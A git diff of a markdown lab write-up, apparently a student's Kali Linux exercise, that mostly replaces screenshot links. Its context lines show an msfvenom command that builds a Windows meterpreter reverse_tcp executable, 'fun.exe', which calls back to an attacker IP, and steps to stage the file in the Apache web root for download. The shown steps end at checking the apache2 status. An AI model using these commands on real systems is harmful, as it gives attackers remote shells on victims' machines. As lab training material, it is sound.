@@ -25,7 +25,8 @@ Open terminal and try execute some kali linux commands
 
 Find the attackers ip address using ifconfig
 ## OUTPUT:
-<img width="1239" height="539" alt="image" src="https://github.com/user-attachments/assets/1a5c5bdd-c533-4cc5-a6aa-ac19d947b829" />
+<img width="1909" height="824" alt="Green Terminal Network Interface Output" src="https://github.com/user-attachments/assets/37e41716-8fbf-4694-9338-f145cacdfa99" />
+
 
 
 
@@ -33,17 +34,20 @@ Create a malicious executable file fun.exe using msfvenom command
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
 ## OUTPUT:
 
-<img width="1262" height="196" alt="image" src="https://github.com/user-attachments/assets/9662948b-78f7-4613-9fbc-9acf1e823868" />
+<img width="1787" height="372" alt="image" src="https://github.com/user-attachments/assets/9582a939-b15b-47e2-a58c-57f3e0e1713f" />
+
 
 copy the fun.exe into the apache /var/www/html folder
 ## OUTPUT:
 
-<img width="1280" height="203" alt="image" src="https://github.com/user-attachments/assets/384aed22-6f0b-4805-8801-b288274bc5f3" />
+<img width="2170" height="725" alt="Terminal Payload Generation Output" src="https://github.com/user-attachments/assets/6428760b-e4c5-48e3-99a4-de53160603d9" />
+
 
 Start apache server
 sudo systemctl apache2 start
 ## OUTPUT:
-<img width="978" height="165" alt="image" src="https://github.com/user-attachments/assets/31f10d7a-0d9a-43ee-97fb-025925f283ed" />
+<img width="1783" height="270" alt="image" src="https://github.com/user-attachments/assets/c9fe8155-a039-40a9-a547-e7e6969b4bf8" />
+
 
 
 Check the status of apache2
